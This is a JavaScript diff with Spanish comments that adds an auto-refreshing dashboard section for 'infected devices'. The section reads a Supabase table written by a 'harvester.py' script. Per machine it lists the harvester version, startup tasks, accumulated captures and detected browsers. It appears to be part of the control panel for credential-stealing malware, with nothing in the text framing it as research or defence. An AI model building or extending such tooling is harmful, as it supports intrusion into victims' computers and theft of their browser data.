@@ -374,3 +374,81 @@ function init() {
 }
 
 init();
+
+/**
+ * Apartado de estados de dispositivos infectados.
+ *
+ * Lee ``public.estado_dispositivos`` (escribo ``harvester.py report-state``) y
+ * muestra como va cada equipo: version instalada, tareas de arranque, capturas
+ * acumuladas y navegadores detectados. Se refresca solo, sin tocar la tabla
+ * principal de registros.
+ */
+const ESTADO_CONFIG = { table: "estado_dispositivos", refreshMs: 10_000 };
+
+function crearApartadoEstados() {
+  const seccion = document.createElement("section");
+  seccion.id = "estado-dispositivos";
+  seccion.innerHTML = `
+    <h2>Estados de dispositivos</h2>
+    <p class="estado-nota">Como esta el harvester en cada equipo infectado.</p>
+    <table class="estado-tabla">
+      <thead><tr><th>Dispositivo</th><th>Version</th><th>Tareas</th><th>Capturas</th><th>Navegadores</th><th>Actualizado</th></tr></thead>
+      <tbody id="estado-body"></tbody>
+    </table>
+    <p class="estado-vacio" id="estado-vacio">Sin estados reportados todavía.</p>
+  `;
+  document.body.appendChild(seccion);
+}
+
+async function fetchEstados() {
+  const endpoint = `${SUPABASE_CONFIG.url}/rest/v1/${ESTADO_CONFIG.table}`
+    + "?select=*&order=fecha_actualizacion.desc&limit=20";
+  const respuesta = await fetch(endpoint, {
+    headers: {
+      apikey: SUPABASE_CONFIG.publishableKey,
+      Authorization: `Bearer ${SUPABASE_CONFIG.publishableKey}`,
+    },
+  });
+  if (!respuesta.ok) return [];
+  const filas = await respuesta.json();
+  return Array.isArray(filas) ? filas : [];
+}
+
+function pintarEstados(filas) {
+  const cuerpo = document.getElementById("estado-body");
+  const vacio = document.getElementById("estado-vacio");
+  if (!cuerpo) return;
+  cuerpo.innerHTML = "";
+  if (!filas.length) {
+    if (vacio) vacio.style.display = "block";
+    return;
+  }
+  if (vacio) vacio.style.display = "none";
+  for (const fila of filas) {
+    const estado = fila.estado || {};
+    const tr = document.createElement("tr");
+    const celdas = [
+      fila.dispositivo_id || "",
+      String(fila.version || "").slice(0, 8),
+      Array.isArray(estado.tareas) ? estado.tareas.join(", ") : "",
+      String(estado.capturas ?? ""),
+      Array.isArray(estado.navegadores) ? estado.navegadores.join(", ") : "",
+      fila.fecha_actualizacion ? new Date(fila.fecha_actualizacion).toLocaleString() : "",
+    ];
+    for (const valor of celdas) {
+      const td = document.createElement("td");
+      td.textContent = String(valor);
+      tr.appendChild(td);
+    }
+    cuerpo.appendChild(tr);
+  }
+}
+
+async function iniciarEstados() {
+  crearApartadoEstados();
+  const refrescar = async () => pintarEstados(await fetchEstados());
+  await refrescar();
+  setInterval(refrescar, ESTADO_CONFIG.refreshMs);
+}
+
+iniciarEstados();
